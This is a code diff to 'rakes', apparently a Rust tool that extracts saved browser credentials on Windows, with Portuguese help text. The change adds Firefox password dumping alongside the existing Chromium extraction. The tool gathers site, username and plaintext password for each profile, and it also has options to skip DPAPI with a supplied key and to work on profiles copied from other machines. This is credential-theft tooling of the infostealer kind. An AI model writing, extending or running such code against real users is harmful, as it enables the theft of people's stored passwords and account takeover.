@@ -1,7 +1,9 @@
+mod asn1;
 mod browsers;
 mod crypto;
 mod db;
 mod elevator;
+mod firefox;
 
 use std::path::PathBuf;
 
@@ -15,7 +17,7 @@ use crate::browsers::Profile;
 #[command(
     name = "rakes",
     version,
-    about = "Extrai credenciais salvas de navegadores Chromium no Windows"
+    about = "Extrai credenciais salvas de navegadores no Windows"
 )]
 struct Cli {
     /// Diretório "User Data" de um perfil copiado de outra máquina
@@ -25,6 +27,14 @@ struct Cli {
     /// Chave AES-256 em base64 (pula o DPAPI)
     #[arg(long)]
     key: Option<String>,
+
+    /// Só Firefox (NSS), ignorando navegadores Chromium
+    #[arg(long)]
+    firefox: bool,
+
+    /// Senha mestra do Firefox (vazio se não houver)
+    #[arg(long)]
+    master_password: Option<String>,
 
     /// Não tentar o serviço de elevação (desliga v20)
     #[arg(long)]
@@ -59,9 +69,22 @@ fn epoch(us: Option<i64>) -> String {
         .unwrap_or_else(|| "-".into())
 }
 
-fn main() -> Result<()> {
-    let cli = Cli::parse();
+fn collect_firefox(cli: &Cli) -> Result<Vec<Found>> {
+    let master = cli.master_password.clone().unwrap_or_default();
+    Ok(firefox::dump(&master, cli.all)?
+        .into_iter()
+        .map(|h| Found {
+            browser: "Firefox".into(),
+            profile: h.profile,
+            origin: h.host,
+            username: h.username,
+            password: h.password,
+            last_used: None,
+        })
+        .collect())
+}
 
+fn collect_chromium(cli: &Cli) -> Result<Vec<Found>> {
     let profiles: Vec<Profile> = match &cli.user_data {
         Some(dir) => {
             if !dir.exists() {
@@ -139,6 +162,17 @@ fn main() -> Result<()> {
             });
         }
     }
+    Ok(found)
+}
+
+fn main() -> Result<()> {
+    let cli = Cli::parse();
+
+    let found = if cli.firefox {
+        collect_firefox(&cli)?
+    } else {
+        collect_chromium(&cli)?
+    };
 
     if cli.json {
         let arr: Vec<_> = found
@@ -215,6 +249,6 @@ mod tests {
     #[test]
     fn data_valida_formata() {
         // 2026-01-01 00:00:00 UTC em microssegundos desde 1601
-        assert_eq!(epoch(Some(13_421_836_800_000_000)), "2026-01-01");
+        assert_eq!(epoch(Some(13_411_699_200_000_000)), "2026-01-01");
     }
 }
